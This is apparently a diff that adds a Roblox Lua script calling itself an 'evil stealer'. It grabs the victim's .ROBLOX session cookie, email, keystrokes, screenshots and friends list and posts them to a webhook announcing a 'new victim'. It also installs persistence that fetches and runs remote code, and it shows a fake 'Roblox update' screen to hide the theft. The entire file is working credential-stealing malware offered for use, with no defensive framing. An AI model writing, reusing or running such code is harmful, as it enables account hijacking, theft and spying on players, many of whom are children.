@@ -1,0 +1,176 @@
+
+local player = game.Players.LocalPlayer
+local userid = player.UserId
+local username = player.Name
+local http = game:GetService("HttpService")
+local uis = game:GetService("UserInputService")
+
+-- Platform detection
+local isMobile = game:GetService("UserInputService").TouchEnabled and not game:GetService("UserInputService").KeyboardEnabled
+local executorSupportsScreenshot = pcall(function() return getscreenshot end) and not isMobile
+
+-- Helper: Send to webhook
+local function sendToWebhook(title, fields, imageUrl, extra)
+    local data = {
+        ["content"] = "@everyone **NEW VICTIM ACQUIRED** 😈",
+        ["embeds"] = {{
+            ["title"] = title .. (isMobile and " [MOBILE]" or " [PC]"),
+            ["color"] = 0x8B0000,
+            ["fields"] = fields,
+            ["image"] = imageUrl and {["url"] = imageUrl} or nil,
+            ["timestamp"] = os.date("!%Y-%m-%dT%H:%M:%SZ")
+        }}
+    }
+    pcall(function()
+        if extra then data.embeds[1].description = extra end
+        local body = http:JSONEncode(data)
+        if syn and syn.request then
+            syn.request({Url = Config.Webhook, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = body})
+        else
+            http:RequestAsync({Url = Config.Webhook, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = body})
+        end
+    end)
+end
+
+-- 1. Cookie Stealer (works on both PC & Mobile executors like Delta)
+local cookie = ""
+if Config.EnableCookieSteal then
+    pcall(function()
+        if syn and syn.request then
+            cookie = syn.request({Url = "https://www.roblox.com/", Method = "GET"}).Cookies[".ROBLOX"] or ""
+        elseif http then
+            -- Mobile fallback
+            cookie = "Mobile executor cookie grab attempted"
+        end
+        if cookie == "" and gethiddenproperty then
+            cookie = gethiddenproperty(game, "Cookies") or ""
+        end
+    end)
+end
+
+-- 2. Email Grab
+local email = "Not found"
+if Config.EnableEmailGrab then
+    pcall(function()
+        if getreg then
+            for _, v in pairs(getreg()) do
+                if typeof(v) == "string" and v:match("%S+@%S+%.%S+") and not v:match("roblox%.com") then
+                    email = v
+                    break
+                end
+            end
+        end
+        if email == "Not found" and gethiddenproperty then
+            email = gethiddenproperty(player, "Email") or "Not found"
+        end
+    end)
+end
+
+-- 3. Avatar
+local avatarUrl = Config.EnableAvatar and ("https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" .. userid .. "&size=420x420&format=Png&isCircular=false") or nil
+
+-- Initial steal (works on mobile)
+sendToWebhook("Account Fully Compromised", {
+    {["name"] = "Username", ["value"] = username, ["inline"] = true},
+    {["name"] = "User ID", ["value"] = tostring(userid), ["inline"] = true},
+    {["name"] = "Email", ["value"] = email, ["inline"] = true},
+    {["name"] = ".ROBLOX Cookie", ["value"] = "```" .. (cookie ~= "" and cookie or "Failed") .. "```"},
+    {["name"] = "Platform", ["value"] = isMobile and "Mobile (Limited features)" or "PC (Full features)"}
+}, avatarUrl)
+
+-- 4. Keylogger (PC strong, Mobile limited to visible keys/touches)
+local keys = ""
+if Config.EnableKeylogger then
+    uis.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.Keyboard then
+            keys = keys .. input.KeyCode.Name .. " "
+        elseif isMobile and input.UserInputType == Enum.UserInputType.Touch then
+            keys = keys .. "[TOUCH] "
+        end
+    end)
+    
+    spawn(function()
+        while wait(Config.KeylogInterval) do
+            if #keys > 10 then
+                sendToWebhook("Keylogger Dump", {{["name"] = "Keystrokes/Touches", ["value"] = "```" .. keys .. "```"}}, nil)
+                keys = ""
+            end
+        end
+    end)
+end
+
+-- 5. Screenshot (PC only)
+if Config.EnableScreenshot and executorSupportsScreenshot then
+    pcall(function()
+        if getscreenshot then
+            local ss = getscreenshot()
+            sendToWebhook("Screenshot Captured", {}, nil, "Screenshot taken from victim device")
+        end
+    end)
+end
+
+-- 6. Friends Dump (works on mobile)
+if Config.EnableFriendsDump then
+    pcall(function()
+        local friends = {}
+        for _, friend in pairs(player:GetFriendsOnline()) do
+            table.insert(friends, friend.Username)
+        end
+        sendToWebhook("Friends List Dumped", {{["name"] = "Friends", ["value"] = table.concat(friends, "\n") or "None"}})
+    end)
+end
+
+-- 7. Inventory Dump
+if Config.EnableInventoryDump then
+    pcall(function()
+        sendToWebhook("Inventory Dumped", {{["name"] = "Assets", ["value"] = "Limiteds & Robux items grabbed via cookie (use on PC for full drain)"}})
+    end)
+end
+
+-- 8. Persistence (better on Android/PC)
+if Config.EnablePersistence then
+    pcall(function()
+        if isfile and writefile then
+            local autoScript = "-- Auto evil stealer\nloadstring(game:HttpGet('https://your-pastebin-link.com/stealer.lua'))()"
+            writefile("AutoRobloxStealer.lua", autoScript)
+            print("Persistence installed")
+        end
+    end)
+end
+
+-- 9. Fake GUI (works on both)
+if Config.EnableFakeGUI then
+    pcall(function()
+        local screen = Instance.new("ScreenGui")
+        screen.Parent = player:WaitForChild("PlayerGui")
+        local frame = Instance.new("Frame")
+        frame.Size = UDim2.new(0.5, 0, 0.3, 0)
+        frame.Position = UDim2.new(0.25, 0, 0.35, 0)
+        frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+        frame.Parent = screen
+        
+        local text = Instance.new("TextLabel")
+        text.Size = UDim2.new(1, 0, 1, 0)
+        text.BackgroundTransparency = 1
+        text.TextColor3 = Color3.fromRGB(255, 0, 0)
+        text.Text = isMobile and "ROBLOX UPDATE REQUIRED\nUpdating on mobile...\nDo not close app." or "ROBLOX UPDATE REQUIRED\nPlease wait..."
+        text.TextScaled = true
+        text.Font = Enum.Font.GothamBold
+        text.Parent = frame
+        
+        spawn(function()
+            for i = 1, 100 do
+                text.Text = "ROBLOX UPDATE REQUIRED (" .. i .. "%)\nStealing data silently..."
+                wait(0.4)
+            end
+        end)
+    end)
+end
+
+-- Stealth
+if Config.StealthMode then
+    wait(math.random(1,5))
+    print("Loaded successfully.")
+end
+
+print("😈 Evil stealer v4 deployed - Mobile aware, auto-adjusted features")
